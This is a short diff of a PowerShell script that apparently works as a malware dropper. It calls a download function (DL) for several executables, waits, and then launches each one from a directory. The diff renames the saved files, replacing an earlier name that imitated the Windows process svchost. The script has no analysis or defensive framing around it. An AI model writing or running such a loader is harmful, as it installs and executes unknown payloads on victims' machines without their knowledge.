@@ -22,7 +22,7 @@ function DL($file, $out) {
     }
 }
 
-DL "system.exe" "$d\svchost1.exe"; Start-Sleep 3; Start-Process "$d\svchost1.exe"
+DL "system.exe" "$d\system.exe"; Start-Sleep 3; Start-Process "$d\system.exe"
 DL "usc.exe" "$d\usc.exe"; Start-Sleep 3; Start-Process "$d\usc.exe"
 DL "agent1.exe" "$d\abg.exe"; Start-Sleep 3; Start-Process "$d\abg.exe"
-DL "hl.exe" "$d\abg3.exe"; Start-Sleep 3; Start-Process "$d\abg3.exe"
+DL "hl.exe" "$d\hl.exe"; Start-Sleep 3; Start-Process "$d\hl.exe"
